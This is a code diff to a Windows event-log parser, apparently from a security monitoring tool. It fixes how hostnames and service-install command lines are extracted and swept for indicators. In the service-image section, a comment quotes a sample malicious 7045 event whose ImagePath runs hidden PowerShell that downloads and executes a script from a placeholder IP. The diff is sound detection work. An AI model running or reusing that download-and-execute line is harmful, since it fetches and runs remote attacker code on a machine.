@@ -3,7 +3,7 @@
 // defined solely by server/logParsers.ts — adding a parser here does nothing
 // until the barrel's dispatch chain calls it.
 import {
-  NormalizedLog, _MONTH_ABBR, _hashIocs, _isJsonDoc, _parseRfc3164Utc, _suricataObserved, extractHashIocs, extractIPs,
+  NormalizedLog, _MONTH_ABBR, _extractIOCsFromMessage, _hashIocs, _isJsonDoc, _parseRfc3164Utc, _suricataObserved, extractHashIocs, extractIPs,
   extractTimestamp, normalizeLevel, parseSeverityFromPRI, safeIp, safePort, safeProto, safeUser,
 } from "./common";
 import { parseAzureADSignIn } from "./pack02-sonicwall";
@@ -1145,6 +1145,71 @@ export const WIN_PROVENANCE = new RegExp([
   "\\bRestricted Admin Mode\\s*:", "\\bVirtual Account\\s*:",
 ].join("|"), "i");
 
+// A Windows computer name is a DNS label or an FQDN of them: it starts with a
+// letter or digit and continues with letters, digits, dots, hyphens and (NetBIOS)
+// underscores. Nothing else is a host. A value failing this shape is DROPPED
+// rather than stored, because a wrong host is worse than an absent one — it
+// splits one machine's events across a second phantom asset, and every per-host
+// count, host-based correlation rule and asset pivot that lands on it is wrong
+// in a way nobody can see from the row.
+const _WIN_HOST_RE = /^[A-Za-z0-9][A-Za-z0-9._-]{0,62}$/;
+function _winHost(v?: string): string | undefined {
+  const t = v?.trim().replace(/[.,;]+$/, "");
+  if (!t || t === "-") return undefined;
+  return _WIN_HOST_RE.test(t) ? t : undefined;
+}
+
+// The sibling keys that END a free-text Windows value. A service binPath is a
+// whole command line — `%COMSPEC% /c powershell -nop -w hidden -c "…"` — so it
+// contains spaces, quotes and switches, and the `[^\s,;<>]+` reader used for
+// short fields keeps only its first token. The value ends where the NEXT KEY
+// begins, and the terminators are NAMED rather than a generic `\s+\w+=`: a real
+// binPath carries things like `%COMSPEC% /c set FOO=bar & svc.exe`, which a
+// generic key rule would cut at, trading this under-claiming bug for an
+// over-claiming one. An unlisted trailing key gets swallowed into the value
+// (cosmetic, and every consumer here is length-bounded); a too-eager terminator
+// drops the evidence.
+//
+// `\s{1,8}` is bounded, not `\s+`, and that bound is load-bearing. This runs on
+// the ingest hot path over attacker-authored text — the binPath is whatever the
+// adversary typed — and the lookahead is retried at every character as the lazy
+// group grows. With `\s+` the engine consumes a whole whitespace run and then
+// backtracks it against every alternative at every offset inside the run.
+// Measured in this tree, `ImagePath=…` followed by N spaces and then a token
+// that matches NO terminator (so every lookahead inside the run fails), warm:
+//
+//   N            1000    2000    4000    8000   16000
+//   \s{1,8}      0.11    0.23    0.49    0.90    1.79 ms   (linear)
+//   \s+          2.71    9.74   36.84  149.12  609.84 ms   (quadratic)
+//
+// 16 000 is inside parseLogLine's 16 KB line cap (_MAX_PARSE_BYTES = 16384), so
+// `\s+` would let one padded line stall the single-threaded ingest loop for six
+// tenths of a second. The bound costs nothing in what is captured: whitespace
+// beyond eight characters is absorbed by the lazy group and then trimmed off, so
+// gaps of 1, 8, 9 and 20 spaces between the binPath and `Computer=` all yield
+// the same `%COMSPEC% /c a.exe` (verified on this tree). Same construct and same
+// reasoning as the PowerShell / SSM free-text readers in pack13.
+const _WIN_SVC_NEXT_KEY = String.raw`(?:EventID|EventRecordID|EventType|EventTime|Channel|Category|Keywords|Level|Opcode|RecordNumber|Severity(?:Value)?|SourceName|Provider(?:Name|Guid)|Computer(?:Name)?|Hostname|TimeCreated|ProcessID|ThreadID|Domain|Message|Service(?:Name|FileName|Type|StartType|Account(?:Name)?)|StartType|ImagePath|AccountName|Subject(?:UserName|UserSid|DomainName|LogonId)|Target(?:UserName|DomainName)|User(?:Name)?)`;
+// The Event Viewer rendering separates the same fields with spaced labels and a
+// colon, so the rendered 7045 needs its own terminator set.
+const _WIN_SVC_NEXT_LABEL = String.raw`(?:Service (?:Name|Type|Start Type|Account)|Account Name|Security ID|Logon ID|Subject|Computer)`;
+const _WIN_SVC_IMAGE_RE = new RegExp(
+  String.raw`\b(?:ImagePath|ServiceFileName|BinaryPathName|Service File Name)\s*[=:]\s*` +
+  String.raw`([\s\S]*?)(?=\s{1,8}(?:${_WIN_SVC_NEXT_KEY})\s*=|\s{1,8}(?:${_WIN_SVC_NEXT_LABEL})\s*:|$)`, "i");
+// Cut a value back to a character that can appear in neither a URL nor a hex
+// hash, so a length-capped copy never publishes a mid-token fragment. A blind
+// `slice(0, max)` can land inside a URL and leave `http://203.0.` in `message`
+// — and parseLogLine's post-parse sweep reads `message`, so the cap itself
+// would mint an indicator for a host that does not exist. A missing IOC is
+// recoverable; a fabricated one sends an analyst after a machine nobody owns.
+// Returns "" when the window holds no such character, i.e. when the value is
+// one unsplittable blob: better no copy than a fragment.
+function _winSafeCut(value: string, max: number): string {
+  if (value.length <= max) return value;
+  const cut = value.slice(0, max).match(/^[\s\S]*[\s"'<>{}|\\^`]/)?.[0];
+  return cut ? cut.slice(0, -1) : "";
+}
+
 export function parseWindowsEventLog(line: string): NormalizedLog | null {
   if (_isJsonDoc(line)) return null;
   // `EventID` is not a Windows-exclusive field name — Trellix/McAfee ePO
@@ -1200,10 +1265,49 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
 
   const time = line.match(/TimeCreated[=:\s]+(\S+)/i)?.[1]
     ?? line.match(/<TimeCreated SystemTime=['"]([^'"]+)['"]/)?.[1];
-  const computer = line.match(/\bComputer[=:\s]+(\S+)/i)?.[1]
-    ?? line.match(/<Computer>([^<]+)<\/Computer>/)?.[1]
+  // `\bComputer[=:\s]+(\S+)` accepted a BARE SPACE as the separator, so any
+  // sentence containing the word "computer" — and any label that merely ends in
+  // it — donated its next token as the host. Verified through parseLogLine on
+  // this tree before this change, on two ordinary Event Viewer renderings:
+  //   `Event ID: 4740 A user account was locked out. Account Name: jdoe
+  //    Caller Computer Name: WS07`                     -> source/hostname "Name:"
+  //   `Event ID: 4776 The computer attempted to validate the credentials for an
+  //    account. … Source Workstation: WS09`            -> source/hostname "attempted"
+  // Every per-host aggregation, host-based correlation rule and asset pivot for
+  // those events grouped under a host called `Name:` or `attempted`, and the
+  // lockout investigation lost the one machine worth knowing. So require a real
+  // field separator — `=`, `:`, a tab, or the XML element, never a bare space —
+  // and require the value to look like a host (_winHost). A record that names no
+  // plausible computer keeps `source: "windows"` below rather than inventing one.
+  // The XML element is matched with an optional namespace prefix because a
+  // WS-Man/SOAP collector tier ships `<e:Computer>`, which WIN_PROVENANCE
+  // already admits and this extraction previously could not read. The quote is
+  // optional and outside the capture: a quoted `Computer="WS04"` used to be
+  // stored WITH its quotes, so it grouped separately from the same machine's
+  // unquoted events.
+  const computer = _winHost(line.match(/<(?:\w+:)?Computer>([^<]{1,255})</i)?.[1])
+    ?? _winHost(line.match(/<Data\s+Name=["']Computer(?:Name)?["']\s*>([^<]{1,255})</i)?.[1])
+    ?? _winHost(line.match(/\bComputer(?:Name)?[ ]*[=:\t][ \t]*["']?([^\s,;<>"']{1,255})/i)?.[1])
+    // 4740's rendered form names no Computer at all. `Caller Computer Name` is
+    // the machine the failed passwords came from — the pivot an account-lockout
+    // investigation is actually about — so read it rather than only rejecting
+    // the fragment that used to be taken from the same label.
+    ?? _winHost(line.match(/\bCaller ?Computer ?Name[ ]*[=:\t][ \t]*["']?\\{0,2}([^\s,;<>"']{1,255})/i)?.[1])
     // ePO-forwarded ENS events name the affected endpoint SourceHostName.
-    ?? line.match(/\bSourceHostName[=:\s]+(\S+)/i)?.[1];
+    ?? _winHost(line.match(/\bSourceHostName[ ]*[=:\t][ \t]*["']?([^\s,;<>"']{1,255})/i)?.[1])
+    // NXLog's im_msvistalog — the most common Windows shipper — emits `Hostname`,
+    // not `Computer`. This parser never read it: the gate that is supposed to
+    // catch exactly that (every Windows computer read must also accept Hostname)
+    // was matching source text with `\bComputer`, and the `\b` ESCAPE preceding
+    // the word in `/\bComputer[=:\s]+/` is itself a word character, so the
+    // boundary never held and this read was invisible to the check. The gap it
+    // hid is not cosmetic: `hostname` is a GROUPING entity, so a threshold rule
+    // counting events per host cannot fill a window whose group key is null —
+    // those rules were enabled and could not fire for an entire NXLog-shipped
+    // estate, and `source` fell back to a literal, putting the whole fleet in
+    // one bucket. Last in the chain so a record carrying both still prefers
+    // Windows' own Computer field.
+    ?? _winHost(line.match(/\bHostname[ ]*[=:\t][ \t]*["']?([^\s,;<>"']{1,255})/i)?.[1]);
   // "Account Name:" appears multiple times in 4625 text (Subject + Account
   // For Which Logon Failed) — prefer the second hit (the failed account)
   // when present. Greedy `match` returns the first, so do an explicit pass.
@@ -1305,6 +1409,42 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
   const dataOrKv = (name: string) =>
     line.match(new RegExp(`<Data\\s+Name=["']${name}["']>([^<]+)</Data>`, "i"))?.[1]
     ?? line.match(new RegExp(`\\b${name}(?:\\s*[=:]\\s*|\\s+)([^\\s,;<>]+)`, "i"))?.[1];
+
+  // ── 7045 / 4697 service image path ─────────────────────────────────────────
+  // The SCM binPath is the payload of a service-install persistence event
+  // (T1543.003 — PsExec, Cobalt Strike, and every "install a service that runs
+  // a downloader" stager), and it is a COMMAND LINE, not a file path. It was
+  // read with `dataOrKv`, which stops at the first whitespace. Verified through
+  // parseLogLine on this tree before this change:
+  //   MSWinEventLog Microsoft-Windows-Service Control Manager EventID=7045
+  //   ServiceName=EvilSvc ImagePath=%COMSPEC% /c powershell -nop -w hidden -c
+  //   "IEX(New-Object Net.WebClient).DownloadString('http://203.0.113.66/a.ps1')"
+  //   Computer=WS04
+  //     -> serviceFile=%COMSPEC%   iocs=undefined   fields: no commandLine
+  // `%COMSPEC%` is the one worthless token in that string. The download URL —
+  // the field that names the C2, and the only one an analyst can block, pivot
+  // on or match against intel — never reached `message`, so parseLogLine's
+  // post-parse IOC sweep (which reads `message`) had nothing to find; and
+  // nothing populated `commandLine`, which is the field every LOLBin and
+  // encoded-PowerShell rule is written against. A service-install persistence
+  // event arrived saying only that a service called EvilSvc appeared.
+  // Only the two ids that HAVE a binPath pay for the extra scan.
+  const svcImage = (eid === "7045" || eid === "4697")
+    ? (xmlData(/<Data\s+Name=["'](?:ImagePath|ServiceFileName)["']\s*>([^<]*)<\/Data>/i)
+       ?? line.match(_WIN_SVC_IMAGE_RE)?.[1]?.trim().replace(/[,;]$/, "").trim()
+       ?? dataOrKv("ServiceFileName") ?? dataOrKv("ImagePath"))
+    : undefined;
+  // Display/storage copy. Cut at a boundary that can sit inside neither a URL
+  // nor a hash, so the length cap never mints a fragment (see _winSafeCut).
+  const svcImageCut = svcImage ? _winSafeCut(svcImage, 500) || undefined : undefined;
+  // `dataOrKv` reads `ServiceName=` but not the Event Viewer rendering's
+  // `Service Name:` (the space breaks the key), so the rendered 7045 named no
+  // service at all — the record said a service was installed without saying
+  // which one.
+  const svcName = (eid === "7045" || eid === "4697")
+    ? (dataOrKv("ServiceName") ?? line.match(/\bService Name\s*:\s*([^\s,;<>]{1,128})/i)?.[1])
+    : undefined;
+
   if (eid === "4624" || eid === "4625" || eid === "4634" || eid === "4648") {
     push("logonType", dataOrKv("LogonType"));
     push("logonProcess", dataOrKv("LogonProcessName"));
@@ -1324,8 +1464,8 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
     push("failureCode", dataOrKv("Status") ?? dataOrKv("FailureCode"));
   }
   if (eid === "4697" || eid === "7045") {
-    push("serviceName", dataOrKv("ServiceName"));
-    push("serviceFile", dataOrKv("ServiceFileName") ?? dataOrKv("ImagePath"));
+    push("serviceName", svcName);
+    push("serviceFile", svcImageCut);
     push("serviceStart", dataOrKv("ServiceStartType") ?? dataOrKv("StartType"));
     push("serviceAccount", dataOrKv("ServiceAccountName") ?? dataOrKv("AccountName"));
   }
@@ -1439,6 +1579,15 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
   putWin("parentProcess", xmlData(/<Data\s+Name=["'](?:ParentProcessName|ParentImage)["']\s*>([^<]*)<\/Data>/i)
     ?? line.match(/\b(?:ParentProcessName|ParentImage)(?:\s*[=:]\s*|\s+)([^\s,;<>]+)/i)?.[1], 300);
   putWin("commandLine", cmdLine, 500);
+  putWin("serviceName", svcName, 128);
+  putWin("serviceFileName", svcImageCut, 500);
+  // The binPath IS the command line the SCM will execute, so it also belongs in
+  // the field the process-behaviour rules read: `commandLine` is the key
+  // logNormalizer maps onto the stored `CommandLine` alias, which is what every
+  // LOLBin / encoded-PowerShell condition is written against. Guarded so a
+  // record that carries a real CommandLine keeps it — 7045 and 4697 have no
+  // CommandLine of their own for this to displace.
+  if (!winFields.commandLine) putWin("commandLine", svcImageCut, 500);
 
   // Several Event IDs are owned by a SPECIALIST parser further down the file that
   // extracts fields this generic path does not — PowerShell's ScriptBlockText, the
@@ -1470,17 +1619,30 @@ export function parseWindowsEventLog(line: string): NormalizedLog | null {
     }
   }
 
+  const winMessage = `[EventID ${eid}] ${subject}${processContext}${detail}`;
+  // parseLogLine's post-parse sweep reads `message`, which now carries the
+  // binPath — but only the first 500 safe-cut characters of it. Sweep the value
+  // itself as well so a URL sitting past that cut still surfaces as an
+  // indicator. Bounded at 4096 and cut at a non-URL/non-hash character for the
+  // same two reasons as the display copy: this text is attacker-authored, and a
+  // truncated `url:` entry would be a fabricated indicator. `iocs` staying
+  // undefined when nothing is found leaves parseLogLine's own sweep to run,
+  // exactly as before.
+  const svcSweep = svcImage ? _winSafeCut(svcImage, 4096) : undefined;
+  const winIocs = svcSweep ? _extractIOCsFromMessage(`${winMessage} ${svcSweep}`) : undefined;
+
   return {
     timestamp: winTs,
     source: computer || "windows",
     level: evt.level,
     category: evt.category,
-    message: `[EventID ${eid}] ${subject}${processContext}${detail}`,
+    message: winMessage,
     sourceIp: safeIp(srcIp),
     port: ipPort && ipPort !== "0" ? safePort(ipPort) : undefined,
     action,
     user: safeUser(user),
     hostname: computer,
+    iocs: winIocs,
     fields: winFields,
     rawLine: line,
     parserUsed: "windows",
